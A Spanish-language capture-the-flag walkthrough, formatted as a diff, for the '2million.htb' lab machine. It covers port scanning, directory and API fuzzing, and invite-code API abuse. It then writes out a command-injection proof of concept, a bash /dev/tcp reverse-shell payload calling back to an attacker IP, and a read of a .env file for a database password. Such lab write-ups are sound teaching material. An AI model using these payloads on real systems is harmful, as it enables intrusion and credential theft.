@@ -1,0 +1,129 @@
+Ping IP
+
+Puertos abiertos 
+sudo nmap -p- --open -sS --min-rate 5000 -n -Pn 10.129.32.1
+22/tcp open  ssh
+80/tcp open  http
+
+Escaneo detallado para ver versiones exactas y dejar que Nmap lance sus scripts básicos de reconocimiento
+sudo nmap -sCV -p 22,80 10.129.32.1 -oN targeted   
+
+Esta máquina usa Virtual Hosting. Si pones la IP en tu navegador, es probable que no funcione bien. Tienes que decirle a tu sistema que 2million.htb apunta a esa IP.
+echo "10.129.32.1 2million.htb" | sudo tee -a /etc/hosts
+
+
+////////////////////////////////////////////////////////////////
+Fuzzing de directorios:
+gobuster dir -u http://2million.htb -w /usr/share/wordlists/dirb/common.txt -b 301,404
+
+Fuzzing de las API
+gobuster dir -u http://2million.htb/api/v1 -w /usr/share/wordlists/dirb/common.txt -b 301,404
+
+Fuzzing de extensiones
+gobuster dir -u http://2million.htb -w /usr/share/wordlists/dirb/common.txt -x php,txt,html,bak -b 301,404
+
+//////////////////////////////////////////////////////////////////////
+
+INvite code 94R8H-QJWLW-QY5QU-RYHRN
+
+2. Fase de Acceso Inicial: Desmontando la Web
+
+Todo empezó al ver que la web http://2million.htb pedía un Invite Code.
+2.1 Inspección del Código (JS Enumeration)
+
+En lugar de usar una herramienta automática, revisamos las tripas de la página de registro.
+
+    Acción: Abrir las herramientas de desarrollador (F12) y revisar la consola o las fuentes.
+
+    Comando/Hallazgo: Encontramos un archivo llamado /js/inviteapi.min.js.
+
+    Comando para leerlo limpio:
+    Bash
+
+    curl -s http://2million.htb/js/inviteapi.min.js | js-beautify
+
+2.2 Manipulación de la API (El primer "Hack")
+
+El archivo JS revelaba una función llamada makeInviteCode().
+
+    Comando en la consola del navegador:
+    JavaScript
+
+    makeInviteCode()
+
+    Resultado: Recibimos una respuesta en ROT13 que decía: "Envíe una solicitud POST a /api/v1/invite/how-to-generate".
+
+2.3 Generación del Código de Invitación
+
+Usamos curl para interactuar con esa API oculta:
+
+    Comando:
+    Bash
+
+curl -X POST http://2million.htb/api/v1/invite/how-to-generate
+
+Resultado: Nos dio un mensaje en Base64. Al decodificarlo, nos dijo que para obtener el código debíamos hacer un POST a /api/v1/invite/generate.
+
+Comando Final de Invitación:
+Bash
+
+    curl -X POST http://2million.htb/api/v1/invite/generate
+
+    (Esto nos dio el código para registrarnos como admin).
+
+3. Descubrimiento de la API de VPN (El punto de quiebre)
+
+Una vez dentro del panel de usuario, buscamos cómo saltar de la web al sistema operativo.
+3.1 Enumeración de Endpoints con Fuzzing
+
+Usamos herramientas de descubrimiento para ver qué más tenía la API.
+
+    Comando (Wfuzz o Gobuster):
+    Bash
+
+    wfuzz -c -z file,/usr/share/wordlists/dirb/common.txt --hc 404 http://2million.htb/api/v1/user/VPN/FUZZ
+
+    Resultado: Encontramos el endpoint /api/v1/user/vpn/generate.
+
+3.2 Inyección de Comandos (Command Injection)
+
+Al probar ese endpoint, vimos que aceptaba un parámetro de nombre de usuario para generar el archivo .ovpn.
+
+    Prueba de concepto (POC):
+    Enviamos un nombre de usuario malicioso para ver si el sistema ejecutaba comandos de Linux:
+    Bash
+
+    curl -X POST http://2million.htb/api/v1/user/vpn/generate -d "username=admin;id"
+
+    Resultado: ¡Éxito! La respuesta del servidor incluyó el resultado del comando id (uid=33(www-data)).
+
+4. Obtención de la Shell Reversa
+
+Con la inyección confirmada, enviamos una shell a nuestra máquina Kali.
+
+    En Kali (Escuchando):
+    Bash
+
+nc -lvnp 4444
+
+Enviando el comando (Payload):
+Bash
+
+    curl -X POST http://2million.htb/api/v1/user/vpn/generate -d "username=admin;bash -c 'bash -i >& /dev/tcp/10.10.15.176/4444 0>&1'"
+
+5. Salto de www-data a admin
+
+Ya dentro de la máquina como el servidor web, buscamos credenciales.
+
+    Comando clave:
+    Bash
+
+cat /var/www/html/.env
+
+Hallazgo: Encontramos DB_PASSWORD=SuperDuperPass123.
+
+Comando para cambiar de usuario:
+Bash
+
+su admin
+# (Introducimos la contraseña encontrada)
